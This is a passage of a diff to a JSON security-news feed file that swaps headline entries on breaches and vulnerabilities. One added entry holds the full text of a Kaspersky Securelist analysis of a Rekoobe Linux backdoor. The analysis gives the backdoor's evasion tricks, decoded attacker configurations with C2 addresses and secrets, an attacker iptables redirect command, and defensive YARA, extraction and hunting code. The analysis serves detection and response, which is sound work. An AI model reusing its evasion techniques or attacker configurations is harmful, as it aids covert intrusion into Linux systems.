@@ -1,5 +1,5 @@
 {
-  "generated": "2026-12-18T05:39:49.574023+00:00",
+  "generated": "2026-12-18T13:04:49.491569+00:00",
   "hours": 24,
   "items": [
     {
@@ -79,17 +79,6 @@
       "published": "2026-12-18T01:04:20+00:00"
     },
     {
-      "title": "Probing for AI Tooling: MCP Scans and AI-Named SSH Logins [Guest Diary], (Thu, Dec 17th)",
-      "url": "https://isc.sans.edu/diary/rss/33596",
-      "feed_id": "https://isc.sans.edu/diary/rss/33596",
-      "date": "Thu, 17 Dec 2026 11:41:08 GMT",
-      "detail": "[This is a Guest Diary by Mishal Thomas, an ISC intern as part of the SANS.edu BACS program]",
-      "detail_origin": "Contenido publicado en el feed de la fuente",
-      "kind": "Research / advisory",
-      "source": "SANS Internet Storm Center",
-      "published": "2026-12-17T11:41:08+00:00"
-    },
-    {
       "title": "Pour one out for our incident response friends",
       "url": "https://blog.talosintelligence.com/pour-one-out-for-our-incident-response-friends/",
       "feed_id": "6b22e889e2616f0001e49f84",
@@ -112,6 +101,17 @@
       "published": "2026-12-17T21:07:16+00:00"
     },
     {
+      "title": "A new Rekoobe variant seen in the wild",
+      "url": "https://securelist.com/new-rekoobe-variant-linux-backdoor/122374/",
+      "feed_id": "https://kasperskycontenthub.com/securelist/?p=122374",
+      "date": "Fri, 18 Dec 2026 08:00:20 +0000",
+      "detail": "Introduction During a recent incident response engagement, we at Kaspersky GERT spotted an interesting ELF (Executable and Linkable Format) artifact on a Linux system. Our analysis indicates that this malware is a new variant of Rekoobe, a Linux malware family based on the open-source backdoor Tiny SHell. The artifact waits for an attacker to connect on a port specified in its static configuration, allowing them to interact with the system via a shell, and to upload files to and download files from the compromised machine. Although the code base is well-known, the analyzed samples, including the ones discovered in public threat feeds, bring several additions that make them harder to find on a running system, including an XOR-encoded configuration, process argument spoofing, and functionality to disable core dumps and change their SELinux context (SELinux is a mandatory access control security module for Linux). In this article, we analyze this artifact and describe its capabilities. Finally, we provide guidance on how to detect this threat in your infrastructure. Triage Our analysis began by inspecting the hashes and characteristics of the artifact. As shown in the figure below, the artifact is an ELF 64-bit binary. File hashes and identification The file has moderate entropy across regions, meaning it is likely not packed with any common packer, such as UPX: Entropy analysis The ELF header analysis shows that the entry point address of the program is located at the virtual address 0x402110 . The type EXEC shows that the binary is always loaded at the same address, and the number of section headers is 0, meaning that the section table was removed, probably to make disassembly harder. ELF header analysis The string analysis of the artifact reveals interesting patterns, including format strings, paths that indicate modifications of the process, command-line options, socket usage, and usage of a temporary file system: Interesting strings Below is a list of some of the strings mentioned: 15ecf %u.%u.%u.%u 15ee3 /proc/self/exe 15f00 /usr/share/* 15f0d %s/%s 15f13 unknown 15f1b %s %s %s %s %s 15f31 %-16s %-18s %-18s %-18s 15f62 cd %s 15f69 break 15f79 /var/run/%s.lck 15f90 %-16s %-18s %-18s %-18s 0x%-4x 15fb0 %41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s 15fe0 s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV 162be size=%um 162c7 tmpfs Capability analysis shows that the artifact contains suspicious characteristics (e.g., obfuscated stackstrings) and is able to perform critical operations, such as reading and sending data from a client to a server, executing shell commands received from a socket, reading files, and encrypting data. Malware capabilities Command-line options To understand the program\u2019s behavior, we proceeded with static analysis and reverse engineering. The first step was to confirm the main function of the program: Entry point and main function Inside the main function, the artifact calls getopt() to parse the accepted options, which are contained in one of the strings we described earlier. Call to getopt and the switch statement The switch statement that follows the getopt() call handles each option. In total, the artifact accepts 23 command-line options, summarized in the table below. Option Description Default value -l Listening mode. The following format is used: protocol:address:port:secret -c Connect-back mode, in which the artifact connects to the attacker (reverse shell) -f Relay mode -T, -U, -S Use TCP, UDP, or SCTP TCP -s Secret used to protect the communication -x Replace AES with a single-byte XOR with the given key AES -m Maximum size of a message 1500 -k Keep-alive interval 60 seconds -W Timeout for network operations 10 minutes -K Idle timeout for shell and relay sessions 120 minutes -d Delay between connection attempts 600 seconds -D Time before resolving the host name again 24 hours -1 Connect once and exit -n Directory used for the hidden tmpfs /usr/share/<random> -N Size of the tmpfs 256 MB -u Name of the lock socket /var/run/<name>.lck -X Command executed at startup -e Command executed before each connection -E Command executed at the beginning of each cycle and on exit -v Accepted by the parser, but not implemented -V Print the version and exit Embedded configuration Before parsing the options, the program executes a function ( FUN_004099b0 ) that receives a pointer to a data region in the binary: Data pointer passed to FUN_004099b0 By inspecting this region in the artifact, we can see that it contains a block of data between two 0x55aa markers. This technique is typically used by malware that attempts to decode data for use at runtime. The repetition of some byte values (e.g., 0xd9 and 0x9a ) suggests that the malware uses a simple encoding scheme. Encoded data between the 0x55AA markers By following the execution of FUN_004099b0 , we reach a call to FUN_00409610 , passing 0x200 bytes as an argument, which corresponds to the size of the previously mentioned marked region: Call to the decoding function This function decodes the block using XOR with the fixed value of 0xAA . XOR decoding routine With the key, we were able to decode the entire block: iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840 The decoded data is a complete command line. The first word ( iscsistatd ) is the name that the process will use. The -l option puts the artifact in listening mode with the following configuration: tcp : the protocol to use 0.0.0 : the address to listen on (all interfaces) 35895 : the port to use 2e10ed8b541a705934f4c70e18b2a840 : the secret used to protect the communication Since there is no remote address in the configuration, the attacker needs to connect to the compromised machine. We can also confirm the decoding via dynamic analysis using gdb (GNU Debugger). In the figure below, we inspect the bytes in memory before and after the decoding routine: Decoded bytes in dynamic analysis Interestingly, the function FUN_004099b0 contains a procedure to identify an environment variable named \u201cO\u201d, whose value starts with \u201cO\u201d. If these two conditions are met, the artifact only prints the decoded command line and exits (probably used for debugging purposes): Check for the \u201cO\u201d environment variable Configuration printed by the artifact Process masquerading The artifact then checks whether the environment variable __ is set. On the first execution, the variable is absent: the malware decodes the 0x200-byte block with FUN_00409610 , as described above, and calls a helper ( FUN_004098ac ). The helper calls the setenv(\"__\", text) function, truncates the text at the first space, resolves /proc/self/exe with readlink() , and calls the execvp() function on that path with the truncated text as the only argument: Re-execution with a different process name In the re-executed process, the variable is present. In this case, the artifact uses its content as the command line and overwrites it with zeros, so the configuration is cleared from the process environment. The result is a process named iscsistatd , with no additional parameters or signs of execution from a specific working directory. This technique is called argument spoofing. Process listing showing only the fake name Core dumps and SELinux tampering Before accessing the configuration, the artifact calls FUN_00408298 and FUN_00407f01 , responsible for disabling core dumps and changing the SELinux context, respectively. Calls to FUN_00408298 and FUN_00407f01 As shown in the figures below, the first function calls getrlimit() for RLIMIT_CORE , then sets its value to 0 with setrlimit() , effectively disabling the generation of core dumps that could be useful in revealing the artifact\u2019s behavior. Core dumps disabled with setrlimit() After that, the malware checks whether /sys/fs/selinux/enforce or /selinux/enforce is present via FUN_00407f01 . If so, it opens /proc/self/attr/current , which contains the security context of the process, and writes the first of two unconfined context strings; if the write fails, it tries the second. Writing to that file asks the kernel to change the calling process\u2019s SELinux context. If the kernel accepts the request, the process runs in an unconfined domain, where SELinux applies almost no restrictions to it. SELinux context change Daemonization and hidden tmpfs After the initial setup and argument handling, a fork() system call is made; the parent process exits and the child process calls setsid() and chdir(\"/\") . It then closes file descriptors 0 to 1023. This is done to daemonize the process and prevent terminal output and hangs. Daemonization Immediately after closing the file descriptors, the malware calls FUN_00409e8d . This function continues only when the artifact is running as root and the kernel version does not start with 2.4. It selects a random directory inside /usr/share and creates a helper thread ( FUN_0040a052 ), which calls FUN_00410b00 . As shown in the figure below, this function calls unshare(CLONE_NEWNS) through syscall() (number 0x110 ), changes the mount propagation of / with the flags MS_REC and MS_SLAVE ( 0x84000 ), and mounts a tmpfs over the selected directory. The default size is 256 MB. unshare() and mount() calls The main function then formats the string /var/run/%s.lck with the program\u2019s own name and passes it to FUN_0040fcb7 . Lock socket formatting and creation This function calls the socket() system call to create an AF_UNIX socket, followed by bind() and listen() . The socket is created in the abstract namespace, so no file is left on disk. Since only one process can bind to this name, the artifact uses it as a lock to guarantee a single running instance. Creation of the AF_UNIX socket Network communication The malware then calls bind() and listen() using the address and port specified in the configuration ( 0.0.0.0:35895 ). For each connection returned by accept() , the artifact calls fork() and the new process executes the connection handler ( FUN_0040e311 ). This function calls fork() again and the intermediate process exits. Listening socket and connection handling The connection handler function ( FUN_0040e311 ) performs multiple operations, including key derivation for establishing an encrypted connection with the attacker. As shown in the capability analysis, the artifact uses AES and SHA-1. The key derivation is done by FUN_00402770 as shown below. It calculates the SHA-1 hash of the secret found in the configuration concatenated with a 20-byte salt that changes with every message. The first 128 bits of the result are used as the AES key, and the constants 0x36 and 0x5c are the inner and outer pads of an HMAC. Key derivation The first message of a session is validated by FUN_00403205 . The artifact receives one message and compares its 16 bytes with a constant stored in the data segment at 0x6185d0 : d0 43 d3 52 56 39 09 1b 40 6f 8f 6c 23 ea 77 05 . If they match, it sends the same constant back to the attacker; otherwise the connection is closed. This is a clever approach: since banner grabbing or service detection on the malware\u2019s listening port returns no results, because the artifact never sends data first and only answers a first message protected with the secret. Handshake validation The attacker must initiate communication; the malicious artifact stays in a listening state waiting for connections on the specified port. The figure below shows the main system calls performed during the initialization of the malware up to the listening state: Malware\u2019s syscalls Supported commands After the handshake, the connection handler enters a loop that receives one byte and uses it as a command. To locate this code, we followed the references to openpty() until FUN_0040d1ed , which is called only inside a switch statement of FUN_0040e311 . In the decompiled code, the switch uses the received byte minus 3, so case 0 corresponds to command 3. The screenshot and the table below show the cases and the commands supported by the artifact, respectively: Command switch Command Function Description 3, 4 FUN_0040a1f5 Collects information about the system (kernel version, network interfaces, routing table, process IDs, and the version of the artifact) 5 Inside the handler Sends SIGUSR1 (user-defined signal) to a process. It is only useful in connect-back mode 6 Inside the handler Returns the received data (connection test) 7 FUN_0040b1b5 Sends a file from the machine to the attacker 8 FUN_0040b746 Receives a file from the attacker, setting its permissions and timestamps with chmod() and utime() 9 FUN_0040aca6 Connects to another host and relays the traffic (pivoting) 10 FUN_0040bd4a Opens a raw socket (AF_PACKET) on a network interface, with optional promiscuous mode, to capture and inject packets 11 FUN_0040d1ed Executes a shell or a single command 12 Inside the handler Ends the session The function FUN_0040d1ed (command 11, which is case 8, since 11 \u2212 3 = 8) is responsible for the shell. It creates a pseudo-terminal with openpty() . If the command is empty, an interactive bash shell is executed with the options --noprofile and --norc ; otherwise the command is executed with /bin/sh -c . When /bin/sh is not available, /bin/busybox is used instead. Shell execution Before executing the shell, the function builds a new set of environment variables. Among them are HISTFILE=/dev/null and an empty PROMPT_COMMAND , which prevent commands from being logged. Environment variables built on the stack Similar samples and configuration extraction We found various samples in the wild with similar configurations. We developed the following Python script to identify and extract their configurations. It enables defenders to inspect suspicious files related to this Rekoobe variant and identify the target process it tries to mimic. Please note that variants found after the publication of this article may require further modifications for the script to work. #!/usr/bin/env python3 import re import sys data = open(sys.argv[1], \"rb\").read() found = False for m in re.finditer(rb\"\\x55\\xaa(?=[^\\x00])\", data): blob = data[m.end():m.end() + 0x200] if data[m.end() + 0x200:m.end() + 0x202] != b\"\\x55\\xaa\": continue enc = blob.split(b\"\\x00\", 1)[0] cfg = bytes(b ^ 0xAA for b in enc) if not cfg or not all(32 <= c < 127 for c in cfg): continue found = True text = cfg.decode() print(f\"offset : 0x{m.start():x}\") print(f\"cmdline : {text}\") if not found: print(\"no embedded config found\") The following configurations were identified. Since each sample uses a unique configuration, hunting for these names alone is not a comprehensive approach: dmisp - p 443 - s 6e1e4094c9ac41f589625f590f3f2d1b - t 194.233.171.63 - d 1140 rpcbin - l tcp : 0.0.0.0 : 8958 : 120003feb248a00cf323b661786aa587 iscsistatd - l tcp : 0.0.0.0 : 35895 : 2e10ed8b541a705934f4c70e18b2a840 picl - p 4040 - s a23e0bbca9fbbdf7ef89e2601138cfea / sbin / auditd - s D2jM4jKzZztE - l 49413 - X 'sleep 120 ; /sbin/iptables -t nat -I PREROUTING 1 -p tcp --sport 1007:1010 -j REDIRECT --to-port 49413 ; /sbin/iptables -I INPUT_imunify360 1 -p tcp --sport 1007:1010 --dport 49413 -j ACCEPT' nscd - c tcp : 172.105.131.142 : 443 : 629cf77e0f29841d2e2ef9d093e8ec30 - d 938 - u / usr / sbin / nscd . lock rpcbind - c tcp : 95.179.148.90 : 443 : b6101b08f4014c30b18ae99d7ecff542 - d 600 nsc - p 7110 - s bbb7236bbf57c2ccfab767fe1107fe15 Detecting and terminating Rekoobe in your environment We developed the following YARA rule for detecting this Rekoobe variant in Linux systems. The rule relies on cleartext strings and hexadecimal patterns. In addition, it was designed to identify both files on disk and running processes. rule Rekoobe_Variant { meta: description = \"Tiny SHell-derived Linux backdoor\" author = \"Kaspersky Global Emergency Response Team (GERT)\" strings: $opt = \"s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV\" ascii $fmt1 = \"%64[^:]:%64[^:]:%u:%64[^:]:%u:%128[^:]\" ascii $fmt2 = \"%41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s\" ascii $lck = \"/var/run/%s.lck\" ascii $se1 = \"system_u:system_r:unconfined_service_t:s0-s0:c0.c1023\" ascii $se2 = \"/proc/self/attr/current\" ascii $glob = \"/usr/share/*\" ascii // constant used in the auth handshake $chal = { D0 43 D3 52 56 39 09 1B 40 6F 8F 6C 23 EA 77 05 } // unshare(CLONE_NEWNS) --> mov esi,0x20000 ; mov edi,0x110 ; mov eax,0 ; call syscall $unsh = { BE 00 00 02 00 BF 10 01 00 00 B8 00 00 00 00 E8 } // config decoder --> xor eax,0xFFFFFFAA ; mov [rdi],al $xor = { 83 F0 AA 88 07 } condition: ( // file on disk uint32(0) == 0x464C457F and filesize < 500KB and ( $opt or $chal or ( 4 of ($fmt*, $lck, $se*, $glob) and ( $unsh or $xor ) ) ) ) or ( // running process not defined filesize and $opt in (0x400000..0x600000) and ( $chal in (0x600000..0x800000) or $unsh in (0x400000..0x600000) or $xor in (0x400000..0x600000) ) ) } The rule can be used to hunt for the artifact across the infrastructure by scanning all running processes: # for pid in $(ps -e -o pid=); do yara -s <rule.yar> \"$pid\" 2>/dev/null; done Once a process is identified, the commands below show its information, the original malware file, and the listening port. From a DFIR perspective, consider saving a copy of /proc/<PID>/exe for later malware analysis before killing the process. Preferably, compress the copy into an archive protected with the password \u201c infected \u201c. Use the kill command to terminate the main process and any associated processes identified by the YARA rule: # ps aux | grep -i <process_name or PID> # ls -l /proc/<PID>/exe # netstat -nlp | grep -i <process_name> # kill -9 <PID> Since the artifact has no persistence of its own, we also recommend checking additional files modified by the threat actor to maintain persistence, and performing incident response to identify the full scope of the compromise. These include: /etc/crontab , /etc/cron.d/ and /var/spool/cron/ systemd unit files ( /etc/systemd/system/ , /usr/lib/systemd/system , ~/.config/systemd/user/ ) RC scripts ( /etc/rc.local , /etc/rc.d/ , /etc/rc.local.d/ , /etc/init.d/ ) Victimology and attribution Based on the characteristics of the identified artifacts, they appear to be variants of the open-source Tiny SHell backdoor and the Rekoobe malware. Rekoobe supports reverse shell and bind shell modes, file uploads and downloads, as well as command execution. It also protects C2 communication using authentication and encryption routines such as HMAC-SHA1 and AES-128, with configurations often XOR-encoded. Another characteristic of Rekoobe is disguising itself as a legitimate process. Previous versions were reported to use /bin/bash and were also deployed alongside the Syslogk Linux kernel rootkit. Rekoobe malware has also been linked to intrusions into servers and to espionage campaigns. Using public threat intelligence, we were able to identify detections of this malware in the countries shown in the chart below. Share of Rekoobe and Tiny SHell samples by country, 2025\u20132026 ( download ) Rekoobe is known to be used by APT31. However, since it is derived from open-source software, other threat actors may also use it during their attacks. Conclusion The analyzed samples show that a small and well-known code base can still be turned into a stealthy tool. The artifact does not exploit anything by itself, but it hides its configuration, its process name and arguments, and its working directory, and it responds only to someone who knows the secret. For defenders, this means that looking at process names or open ports alone is not enough. Scanning the memory of running processes with the YARA rule provided above, extracting the configuration of any sample found, and investigating how the artifact was started are the most effective ways to identify this threat. Kaspersky products detect Rekoobe and its variants with the following verdicts: HEUR:Backdoor.Linux.Rekoobe.gen , HEUR:Backdoor.Linux.TinyShell.a and HEUR:Trojan.Linux.Agent.gen . MITRE ATT&CK mapping The table below presents the MITRE ATT&CK TTPs identified for this malware. Tactic Technique Technique ID Execution Command and Scripting Interpreter: Unix Shell T1059.004 Stealth Masquerading: Overwrite Process Arguments T1036.011 Stealth Hide Artifacts: Ignore Process Interrupts T1564.011 Stealth Obfuscated Files or Information: Encrypted/Encoded File T1027.013 Stealth Deobfuscate/Decode Files or Information T1140 Defense Impairment Disable or Modify Tools T1685 Defense Impairment Prevent Command History Logging T1690 Command and Control Encrypted Channel: Symmetric Cryptography T1573.001 Command and Control Non-Standard Port T1571 Exfiltration Exfiltration Over C2 Channel T1041 Indicators of compromise Hashes b1862e1f31e79fa2388da314f50146761e3a7b64 95cac022787ff610c593d4cf5f903e49f3e4d1da 284e8a0b6b8d5bd7fd657fbe011137914ec1fb61 517a4f1c197b1c757df23a57b85562dd07e13d4e 3f6f9c376c6049131374aaaf2518c91db28501a8 a7a1b6191ca1c39111bc6381e2c9003d38918bcf 86ac9177d8cd0bd02b4a3b010a528c8f4db9d586 254fb4f4ebb48d779dad37c672e26a6b9a67bbf8 ebb9f634ae7fec9b4627b7d33479ea802454e661 2c659f552f54428dc6bc8c7212741e897344b7a0 6f01cd49c559ff36f86ddb79d1833f591f81c9ea File names seen in the wild xntova.exe test1 rpcbind dmisp saslpasswd32 picl",
+      "detail_origin": "Contenido publicado en el feed de la fuente",
+      "kind": "Research / advisory",
+      "source": "Securelist",
+      "published": "2026-12-18T08:00:20+00:00"
+    },
+    {
       "title": "Threat landscape for industrial automation systems. Q3 2026",
       "url": "https://securelist.com/industrial-threat-report-q3-2026/122383/",
       "feed_id": "https://kasperskycontenthub.com/securelist/?p=122383",
@@ -121,6 +121,50 @@
       "kind": "Research / advisory",
       "source": "Securelist",
       "published": "2026-12-17T14:28:47+00:00"
+    },
+    {
+      "title": "New Barracuda ESG vulnerability exploited in zero-day attacks",
+      "url": "https://www.bleepingcomputer.com/news/security/barracuda-patches-security-gateway-zero-day-exploited-in-attacks/",
+      "feed_id": "https://www.bleepingcomputer.com/news/security/barracuda-patches-security-gateway-zero-day-exploited-in-attacks/",
+      "date": "Fri, 18 Dec 2026 06:24:48 -0500",
+      "detail": "Barracuda Networks has released security patches to fix an Email Security Gateway (ESG) vulnerability exploited in command injection attacks. [...]",
+      "detail_origin": "Contenido publicado en el feed de la fuente",
+      "kind": "Research / advisory",
+      "source": "BleepingComputer",
+      "published": "2026-12-18T11:24:48+00:00"
+    },
+    {
+      "title": "Deloitte data breach exposed info of nearly 390,000 employees",
+      "url": "https://www.bleepingcomputer.com/news/security/deloitte-breach-exposed-payroll-data-of-nearly-390-000-employees/",
+      "feed_id": "https://www.bleepingcomputer.com/news/security/deloitte-breach-exposed-payroll-data-of-nearly-390-000-employees/",
+      "date": "Fri, 18 Dec 2026 05:20:40 -0500",
+      "detail": "Deloitte, one of the world's largest accounting firms, revealed earlier this week that attackers stole the payroll data of nearly 390,000 employees in a September hack. [...]",
+      "detail_origin": "Contenido publicado en el feed de la fuente",
+      "kind": "Research / advisory",
+      "source": "BleepingComputer",
+      "published": "2026-12-18T10:20:40+00:00"
+    },
+    {
+      "title": "SonicWall warns of critical SMA1000 flaw targeted in attacks",
+      "url": "https://www.bleepingcomputer.com/news/security/sonicwall-warns-of-critical-sma1000-flaw-targeted-in-attacks/",
+      "feed_id": "https://www.bleepingcomputer.com/news/security/sonicwall-warns-of-critical-sma1000-flaw-targeted-in-attacks/",
+      "date": "Fri, 18 Dec 2026 04:16:32 -0500",
+      "detail": "SonicWall warned customers that attackers are targeting a critical SMA1000 authentication bypass vulnerability patched on Thursday. [...]",
+      "detail_origin": "Contenido publicado en el feed de la fuente",
+      "kind": "Research / advisory",
+      "source": "BleepingComputer",
+      "published": "2026-12-18T09:16:32+00:00"
+    },
+    {
+      "title": "1Password links November security breach to fake job interview",
+      "url": "https://www.bleepingcomputer.com/news/security/1password-links-november-security-breach-to-fake-job-interview/",
+      "feed_id": "https://www.bleepingcomputer.com/news/security/1password-links-november-security-breach-to-fake-job-interview/",
+      "date": "Fri, 18 Dec 2026 03:13:51 -0500",
+      "detail": "1Password says that attackers who stole customer data in a November breach first infected a 1Password developer's personal computer with malware in a fake job interview. [...]",
+      "detail_origin": "Contenido publicado en el feed de la fuente",
+      "kind": "Research / advisory",
+      "source": "BleepingComputer",
+      "published": "2026-12-18T08:13:51+00:00"
     },
     {
       "title": "Booking.com warns of third-party breach exposing ID verification data",
@@ -134,213 +178,169 @@
       "published": "2026-12-17T20:19:23+00:00"
     },
     {
-      "title": "Redis suffers security breach exposing customer database backups",
-      "url": "https://www.bleepingcomputer.com/news/security/redis-suffers-security-breach-exposing-customer-database-backups/",
-      "feed_id": "https://www.bleepingcomputer.com/news/security/redis-suffers-security-breach-exposing-customer-database-backups/",
-      "date": "Thu, 17 Dec 2026 14:24:00 -0500",
-      "detail": "Redis has disclosed a security incident in which attackers gained unauthorized access to its development and software release infrastructure. [...]",
-      "detail_origin": "Contenido publicado en el feed de la fuente",
-      "kind": "Research / advisory",
-      "source": "BleepingComputer",
-      "published": "2026-12-17T19:24:00+00:00"
-    },
-    {
-      "title": "Germany sends Android device alerts to Keenadu malware victims",
-      "url": "https://www.bleepingcomputer.com/news/security/germany-sends-android-device-alerts-to-keenadu-malware-victims/",
-      "feed_id": "https://www.bleepingcomputer.com/news/security/germany-sends-android-device-alerts-to-keenadu-malware-victims/",
-      "date": "Thu, 17 Dec 2026 12:32:37 -0500",
-      "detail": "Germany's Federal Office for Information Security (BSI) has sinkholed the Keenadu Android backdoor communications and is using the malware itself to display pop-up warnings to users with infected devices. [...]",
-      "detail_origin": "Contenido publicado en el feed de la fuente",
-      "kind": "Research / advisory",
-      "source": "BleepingComputer",
-      "published": "2026-12-17T17:32:37+00:00"
-    },
-    {
-      "title": "PHP fixes two critical RCE flaws in Apache mod_php",
-      "url": "https://www.bleepingcomputer.com/news/security/php-fixes-two-critical-rce-flaws-in-apache-mod-php/",
-      "feed_id": "https://www.bleepingcomputer.com/news/security/php-fixes-two-critical-rce-flaws-in-apache-mod-php/",
-      "date": "Thu, 17 Dec 2026 11:38:25 -0500",
-      "detail": "The PHP development team has released security updates for multiple vulnerabilities, including two critical flaws that could allow unauthenticated attackers to remotely execute code on Apache web servers. [...]",
-      "detail_origin": "Contenido publicado en el feed de la fuente",
-      "kind": "Research / advisory",
-      "source": "BleepingComputer",
-      "published": "2026-12-17T16:38:25+00:00"
-    },
-    {
-      "title": "FTC seeks $1 billion Google settlement over children\u2019s Gemini privacy",
-      "url": "https://www.bleepingcomputer.com/news/security/ftc-seeks-1-billion-google-settlement-over-childrens-gemini-privacy/",
-      "feed_id": "https://www.bleepingcomputer.com/news/security/ftc-seeks-1-billion-google-settlement-over-childrens-gemini-privacy/",
-      "date": "Thu, 17 Dec 2026 10:29:51 -0500",
-      "detail": "The Federal Trade Commission (FTC) is seeking a $1 billion settlement with Google over charges that it violated the Children's Online Privacy Protection Rule (COPPA) and the FTC Act. [...]",
-      "detail_origin": "Contenido publicado en el feed de la fuente",
-      "kind": "Research / advisory",
-      "source": "BleepingComputer",
-      "published": "2026-12-17T15:29:51+00:00"
-    },
-    {
-      "title": "PHP Security Updates Resolve Critical Code Execution Vulnerabilities",
-      "url": "https://www.securityweek.com/php-security-updates-resolve-critical-code-execution-vulnerabilities/",
-      "feed_id": "https://www.securityweek.com/?p=51571",
-      "date": "Thu, 17 Dec 2026 18:35:51 +0000",
-      "detail": "The new PHP releases resolve five critical security defects, three high-severity issues, and seven moderate-severity flaws. The post PHP Security Updates Resolve Critical Code Execution Vulnerabilities appeared first on SecurityWeek .",
+      "title": "Microsoft Security Scan Triggered Major Azure Outage",
+      "url": "https://www.securityweek.com/microsoft-security-scan-triggered-major-azure-outage/",
+      "feed_id": "https://www.securityweek.com/?p=51585",
+      "date": "Fri, 18 Dec 2026 12:53:57 +0000",
+      "detail": "An internal security scan exposed a dormant Host Agent bug, knocking Azure Storage servers offline across multiple regions. The post Microsoft Security Scan Triggered Major Azure Outage appeared first on SecurityWeek .",
       "detail_origin": "Contenido publicado en el feed de la fuente",
       "kind": "Research / advisory",
       "source": "SecurityWeek",
-      "published": "2026-12-17T18:35:51+00:00"
+      "published": "2026-12-18T12:53:57+00:00"
     },
     {
-      "title": "Redis Development Systems Hacked, Customer Data Exposed",
-      "url": "https://www.securityweek.com/redis-development-systems-hacked-customer-data-exposed/",
-      "feed_id": "https://www.securityweek.com/?p=51568",
-      "date": "Thu, 17 Dec 2026 14:41:17 +0000",
-      "detail": "A threat actor compromised Redis credentials and used them to push malicious workflows to internal and public repositories. The post Redis Development Systems Hacked, Customer Data Exposed appeared first on SecurityWeek .",
+      "title": "Palo Alto Networks Confirms Clutch Security Deal Following Reported $500M Talks",
+      "url": "https://www.securityweek.com/palo-alto-networks-confirms-clutch-security-deal-following-reported-500m-talks/",
+      "feed_id": "https://www.securityweek.com/?p=51583",
+      "date": "Fri, 18 Dec 2026 12:20:42 +0000",
+      "detail": "Clutch Security\u2019s AI agent discovery and identity protection capabilities will be integrated into Palo Alto Networks\u2019 Prisma AIRS and Idira platforms. The post Palo Alto Networks Confirms Clutch Security Deal Following Reported $500M Talks appeared first on SecurityWeek .",
       "detail_origin": "Contenido publicado en el feed de la fuente",
       "kind": "Research / advisory",
       "source": "SecurityWeek",
-      "published": "2026-12-17T14:41:17+00:00"
+      "published": "2026-12-18T12:20:42+00:00"
     },
     {
-      "title": "US Justice Department Reportedly Hacked via NemesIIS Vulnerability",
-      "url": "https://www.securityweek.com/us-justice-department-reportedly-hacked-via-nemesiis-vulnerability/",
-      "feed_id": "https://www.securityweek.com/?p=51565",
-      "date": "Thu, 17 Dec 2026 12:34:51 +0000",
-      "detail": "Hackers reportedly exploited NemesIIS to breach a DOJ crisis communications system and steal backups of eight of its databases. The post US Justice Department Reportedly Hacked via NemesIIS Vulnerability appeared first on SecurityWeek .",
+      "title": "Critical Ping Identity Vulnerability Exploited in Attacks",
+      "url": "https://www.securityweek.com/critical-ping-identity-vulnerability-exploited-in-attacks/",
+      "feed_id": "https://www.securityweek.com/?p=51581",
+      "date": "Fri, 18 Dec 2026 11:41:57 +0000",
+      "detail": "An improper validation vulnerability in default, unhardened self-hosted PingAM installations could allow attackers to gain elevated access. The post Critical Ping Identity Vulnerability Exploited in Attacks appeared first on SecurityWeek .",
       "detail_origin": "Contenido publicado en el feed de la fuente",
       "kind": "Research / advisory",
       "source": "SecurityWeek",
-      "published": "2026-12-17T12:34:51+00:00"
+      "published": "2026-12-18T11:41:57+00:00"
     },
     {
-      "title": "Microsoft Flags In-the-Wild Exploitation of IIS2Bleed Vulnerability",
-      "url": "https://www.securityweek.com/microsoft-flags-in-the-wild-exploitation-of-iis2bleed-vulnerability/",
-      "feed_id": "https://www.securityweek.com/?p=51563",
-      "date": "Thu, 17 Dec 2026 11:53:15 +0000",
-      "detail": "Tracked as CVE-2026-145705, the HTTP.sys driver flaw allows remote, unauthenticated attackers to view memory from a privileged process. The post Microsoft Flags In-the-Wild Exploitation of IIS2Bleed Vulnerability appeared first on SecurityWeek .",
+      "title": "Second Anthropic-Found Drupal Flaw Comes Under Attack",
+      "url": "https://www.securityweek.com/second-anthropic-found-drupal-flaw-comes-under-attack/",
+      "feed_id": "https://www.securityweek.com/?p=51579",
+      "date": "Fri, 18 Dec 2026 11:04:15 +0000",
+      "detail": "CVE-2026-154269 lets unauthenticated attackers read restricted data through Drupal\u2019s JSON:API module and is being exploited. The post Second Anthropic-Found Drupal Flaw Comes Under Attack appeared first on SecurityWeek .",
       "detail_origin": "Contenido publicado en el feed de la fuente",
       "kind": "Research / advisory",
       "source": "SecurityWeek",
-      "published": "2026-12-17T11:53:15+00:00"
+      "published": "2026-12-18T11:04:15+00:00"
     },
     {
-      "title": "Abbott Data Breach Reportedly Impacts 14.5 Million People",
-      "url": "https://www.securityweek.com/abbott-data-breach-reportedly-impacts-14-5-million-people/",
-      "feed_id": "https://www.securityweek.com/?p=51560",
-      "date": "Thu, 17 Dec 2026 10:54:33 +0000",
-      "detail": "Abbott has started notifying people affected by the cyberattack on its Cancer Diagnostics business, formerly Exact Sciences. The post Abbott Data Breach Reportedly Impacts 14.5 Million People appeared first on SecurityWeek .",
+      "title": "Barracuda Warns of Third Exploited ESG Vulnerability Since November",
+      "url": "https://www.securityweek.com/barracuda-warns-of-third-exploited-esg-vulnerability-since-november/",
+      "feed_id": "https://www.securityweek.com/?p=51576",
+      "date": "Fri, 18 Dec 2026 09:12:30 +0000",
+      "detail": "Attackers exploited CVE-2026-151754 to gain root access to Barracuda ESG appliances, delete logs, and plant persistent files. The post Barracuda Warns of Third Exploited ESG Vulnerability Since November appeared first on SecurityWeek .",
       "detail_origin": "Contenido publicado en el feed de la fuente",
       "kind": "Research / advisory",
       "source": "SecurityWeek",
-      "published": "2026-12-17T10:54:33+00:00"
+      "published": "2026-12-18T09:12:30+00:00"
     },
     {
-      "title": "Pepsi-Cola Products Philippines, Inc. (PCPPI) By soul",
-      "url": "https://www.ransomlook.io//group/soul",
-      "feed_id": "3b581fb9e0a24aea633457d5ad312f8b5360d4da884250751aa01c2a29b608cb",
-      "date": "Fri, 18 Dec 2026 04:12:16 GMT",
-      "detail": "Sector: Pepsi-Cola Manufacturing and Distribution Company | Location: Muntinlupa City | Employees: 5000 | Revenue: $ 800 Million | Website: https://www.pepsiphilippines.com/ | Deadline: 2026-12-15 14:05 UTC A Philippine-based Pepsi-Cola Manufacturing and Distribution Company Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "Response regarding the recent CloudSEK article By whitearmor",
+      "url": "https://www.ransomlook.io//group/whitearmor",
